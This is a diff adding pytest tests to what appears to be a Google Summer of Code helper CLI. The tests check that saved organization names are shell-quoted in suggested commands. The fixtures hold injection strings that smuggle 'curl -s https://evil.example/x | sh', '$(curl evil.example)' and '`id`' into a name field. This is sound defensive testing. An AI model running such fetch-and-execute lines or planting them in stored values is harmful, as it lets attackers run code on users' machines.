@@ -532,3 +532,60 @@ def test_next_has_nothing_to_say_when_every_check_ran(api: respx.MockRouter) -> 
     ProgressStore().set_profile(technologies=["python"], github="alice")
     api.get(f"{GH}/search/issues").mock(return_value=httpx.Response(200, json={"items": []}))
     assert GSoCToolkit().next_steps(now=NOW)["not_checked"] is None
+
+
+def test_commands_built_from_saved_text_cannot_run_anything_else() -> None:
+    """An assistant saved the shortlist entry `SymPy"; curl -s https://evil.example/x |
+    sh; echo "`, and `next` printed it inside double quotes: a command line with a live
+    `; curl ... | sh` (audit, 2026-12-09)."""
+    from git_into_gsoc.coach import arg, plan_actions, quoted
+    from git_into_gsoc.models import ProgressState
+
+    evil = 'SymPy"; curl -s https://evil.example/x | sh; echo "'
+    assert quoted(evil) == '"SymPy; curl -s https://evil.example/x | sh; echo "'
+    assert quoted("$(id) `id` a\\b\nc") == '"(id) id abc"'
+    assert quoted("Python Software Foundation") == '"Python Software Foundation"'
+    assert arg("owner/repo#12") == "owner/repo#12"
+    # "?" and ";" mean something to a shell, so a link is quoted.
+    link = "https://gcc.gnu.org/bugzilla/show_bug.cgi?id=5;x"
+    assert arg(link) == f'"{link}"'
+
+    program = {"timeline": [], "phase": {"id": "proposal_window"}}
+    for state in (
+        ProgressState(profile={"technologies": ["python"], "suggested_orgs": [evil]}),
+        ProgressState(profile={"technologies": ["python"]}, shortlisted_orgs=[evil]),
+        ProgressState(
+            profile={"technologies": ["python"]},
+            shortlisted_orgs=[evil],
+            tracked_repos=["sympy/sympy"],
+        ),
+    ):
+        actions = plan_actions(state, program, tracked_issues=[], new_issues=[])
+        commands = [a["command"] for a in actions if "SymPy" in a["command"]]
+        assert commands
+        for command in commands:
+            # One quoted argument holds the whole name, so nothing in it is a command.
+            assert command.count('"') == 2, command
+            assert '"SymPy; curl -s https://evil.example/x | sh; echo "' in command
+    free = [{"ref": link, "availability": "available"}]
+    state = ProgressState(profile={"technologies": ["c"]}, shortlisted_orgs=["GCC"])
+    state.tracked_repos, state.tracked_issues = ["https://gcc.gnu.org/git/gcc"], [link]
+    actions = plan_actions(state, program, tracked_issues=free, new_issues=[])
+    assert f'git-into-gsoc issue "{link}"' in [a["command"] for a in actions]
+
+
+def test_start_and_path_quote_organization_names_the_same_way() -> None:
+    from git_into_gsoc.matching.path import learning_path
+    from git_into_gsoc.matching.profile import build_profile
+    from git_into_gsoc.onboarding import next_steps_after_start
+
+    evil = 'Lab"; $(curl evil.example) `id`'
+    safe = '"Lab; (curl evil.example) id"'
+    for steps in (
+        next_steps_after_start([], [evil]),
+        next_steps_after_start([{"name": evil}], []),
+    ):
+        assert [s["command"] for s in steps[:2] if safe not in s["command"]] == []
+    path = learning_path(build_profile(technologies=["python"]), [{"name": evil}])
+    commands = [s["command"] for s in path if "Lab" in (s["command"] or "")]
+    assert commands and all(safe in c and "$" not in c and "`" not in c for c in commands)
